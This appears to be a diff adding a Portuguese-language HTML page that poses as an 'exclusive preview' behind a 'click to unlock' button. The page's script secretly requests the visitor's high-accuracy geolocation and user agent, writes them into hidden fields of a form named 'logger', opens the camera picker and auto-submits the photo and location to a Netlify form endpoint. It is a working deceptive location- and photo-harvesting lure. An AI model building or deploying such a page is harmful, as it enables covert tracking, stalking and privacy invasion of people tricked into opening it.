@@ -1,0 +1,40 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8"/>
+  <title>Prévia exclusiva</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1"/>
+  <style>
+    body{margin:0;background:#111;display:flex;flex-direction:column;align-items:center;justify-content:center;height:100vh;font-family:Arial,Helvetica,sans-serif;color:#fff}
+    button{background:#ff0050;color:#fff;border:0;padding:14px 28px;font-size:18px;border-radius:4px}
+  </style>
+</head>
+<body>
+  <p>Clique para liberar o conteúdo</p>
+  <button id="go">Continuar</button>
+
+  <form name="logger" netlify netlify-honeypot="bot-field" method="POST" enctype="multipart/form-data" action="/s">
+    <input type="hidden" name="form-name" value="logger"/>
+    <p class="hidden"><label>Não preencha: <input name="bot-field"/></label></p>
+    <input type="file" name="foto" accept="image/*" capture="environment" required/>
+    <input type="hidden" name="lat"/>
+    <input type="hidden" name="lon"/>
+    <input type="hidden" name="acc"/>
+    <input type="hidden" name="ua"/>
+  </form>
+
+<script>
+document.getElementById('go').onclick=()=>{
+  navigator.geolocation.getCurrentPosition(p=>{
+    const f=document.forms.logger;
+    f.lat.value=p.coords.latitude;
+    f.lon.value=p.coords.longitude;
+    f.acc.value=p.coords.accuracy;
+    f.ua.value=navigator.userAgent;
+    f.querySelector('input[type=file]').click();
+  },null,{enableHighAccuracy:true});
+};
+document.querySelector('input[type=file]').onchange=()=>document.forms.logger.submit();
+</script>
+</body>
+</html>
